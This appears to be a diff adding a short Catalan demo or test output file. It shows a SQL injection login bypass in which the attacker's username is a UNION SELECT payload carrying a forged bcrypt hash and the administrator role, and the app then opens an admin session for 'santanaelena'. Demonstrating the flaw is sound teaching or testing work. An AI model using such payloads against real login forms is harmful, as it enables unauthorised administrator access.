@@ -1,0 +1,9 @@
+
+======================================================================
+Login com a santanaelena (administrador) amb una contrasenya inventada
+======================================================================
+Usuari que escriu l'atacant:
+  zz' UNION SELECT 1, 'santanaelena', '$2b$04$wBVBOeeRqcniSG4wtScchuRD.G14HF102oLK.blBrbzzn8xTz6lDa', 'actiu', 'administrador' -- 
+Contrasenya: atacant
+
+  L'app obre la sessió de: {'id_usuari': 1, 'nom_usuari': 'santanaelena', 'estat': 'actiu', 'rol': 'administrador'}
